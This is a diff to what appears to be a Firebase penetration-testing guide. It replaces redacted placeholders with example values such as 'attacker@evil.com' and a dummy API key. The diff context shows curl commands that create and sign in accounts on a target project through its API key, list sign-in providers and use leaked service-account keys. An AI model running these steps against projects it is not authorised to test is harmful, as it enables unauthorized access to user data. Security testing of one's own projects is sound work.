@@ -89,7 +89,7 @@ curl --max-time 30 --connect-timeout 10 -sk "https://$TARGET/firebase.json" | py
 
 ## Phase 2 — Firebase Project Reconnaissance
 
-Once you have a Firebase API key (format: `AIza<REDACTED>`), you can probe the project.
+Once you have a Firebase API key (format: `AIzaSyXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX`), you can probe the project.
 
 ### 2.1 Identify Firebase Project ID
 ```bash
@@ -283,7 +283,7 @@ curl --max-time 30 --connect-timeout 10 -sk -X POST "https://firebasestorage.goo
 curl --max-time 30 --connect-timeout 10 -sk "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=$API_KEY" \
   -H "Content-Type: application/json" \
   -d '{
-    "email": "<EMAIL-REDACTED>",
+    "email": "attacker@evil.com",
     "password": "Password123!",
     "returnSecureToken": true
   }'
@@ -296,7 +296,7 @@ curl --max-time 30 --connect-timeout 10 -sk "https://identitytoolkit.googleapis.
 curl --max-time 30 --connect-timeout 10 -sk "https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword?key=$API_KEY" \
   -H "Content-Type: application/json" \
   -d '{
-    "email": "<EMAIL-REDACTED>",
+    "email": "attacker@evil.com",
     "password": "Password123!",
     "returnSecureToken": true
   }'
@@ -310,7 +310,7 @@ ID_TOKEN=$(...)
 # Check which auth providers are enabled
 curl --max-time 30 --connect-timeout 10 -sk "https://identitytoolkit.googleapis.com/v1/accounts:createAuthUri?key=$API_KEY" \
   -H "Content-Type: application/json" \
-  -d '{"identifier": "<EMAIL-REDACTED>", "continueUri": "http://localhost"}'
+  -d '{"identifier": "test@test.com", "continueUri": "http://localhost"}'
 # Response shows: allSignInMethods (password, google.com, facebook.com, etc.)
 ```
 
@@ -326,10 +326,8 @@ If you find a Firebase/GCP service account JSON file:
 #   "type": "service_account",
 #   "project_id": "...",
 #   "private_key_id": "...",
-#   "private_key": "-----BEGIN PRIVATE KEY-----
-<REDACTED>
------END PRIVATE KEY-----\n",
-#   "client_email": "<EMAIL-REDACTED>",
+#   "private_key": "-----BEGIN PRIVATE KEY-----\n...\n-----END PRIVATE KEY-----\n",
+#   "client_email": "...@....gserviceaccount.com",
 #   "client_id": "...",
 #   "auth_uri": "https://accounts.google.com/o/oauth2/auth",
 #   "token_uri": "https://oauth2.googleapis.com/token"
